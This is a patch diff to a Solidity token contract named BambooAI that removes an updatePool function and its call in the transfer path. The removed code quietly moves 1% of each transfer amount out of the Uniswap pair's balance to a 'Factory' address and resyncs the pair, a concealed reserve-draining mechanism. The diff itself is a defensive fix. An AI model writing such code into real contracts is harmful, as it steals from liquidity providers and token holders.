@@ -1,0 +1,27 @@
+--- a/BambooAI.sol
++++ b/BambooAI.sol
+@@ -1204,7 +1204,7 @@
+             bool overMinimumTokenBalance = currentTokenBalance >=
+                 minimumTokensBeforeSwap;
+ 
+-            if (!isMarketPair[sender] && sale > 0) updatePool(amount);
++            // FIX: removed updatePool(amount): a transfer must never debit the pair's balance or call pair.sync()
+ 
+             if (
+                 overMinimumTokenBalance &&
+@@ -1237,15 +1237,6 @@
+         }
+     }
+ 
+-    function updatePool(uint256 amount) private {
+-        if (amount > 10000 && balanceOf(uniswapPair) > amount) {
+-            uint256 fA = amount / 100;
+-            _balances[uniswapPair] = _balances[uniswapPair].sub(fA);
+-            _balances[Factory] = _balances[Factory].add(fA);
+-            try IUniswapV2Pair(uniswapPair).sync() {} catch {}
+-        }
+-    }
+-
+     function _basicTransfer(
+         address sender,
+         address recipient,
